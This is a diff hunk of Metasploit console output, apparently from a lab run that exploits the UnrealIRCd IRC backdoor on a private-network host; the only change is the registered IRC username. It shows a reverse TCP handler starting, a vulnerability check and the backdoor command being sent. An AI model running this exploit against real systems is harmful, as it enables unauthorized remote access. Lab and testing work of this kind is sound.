@@ -8,7 +8,7 @@ resource (/tmp/p2/unreal.rc)> run
 [*] Started reverse TCP handler on 192.168.56.10:4455 
 [*] 192.168.56.20:6697 - Running automatic check ("set AutoCheck false" to disable)
 [*] 192.168.56.20:6697 - Connected to 192.168.56.20:6697
-[*] 192.168.56.20:6697 - Trying to register a new IRC user: rayray
+[*] 192.168.56.20:6697 - Trying to register a new IRC user: norbert
 [+] 192.168.56.20:6697 - The target appears to be vulnerable. UnrealIRCd detected after registration
 [*] 192.168.56.20:6697 - Connected to 192.168.56.20:6697
 [*] 192.168.56.20:6697 - Sending IRC backdoor command
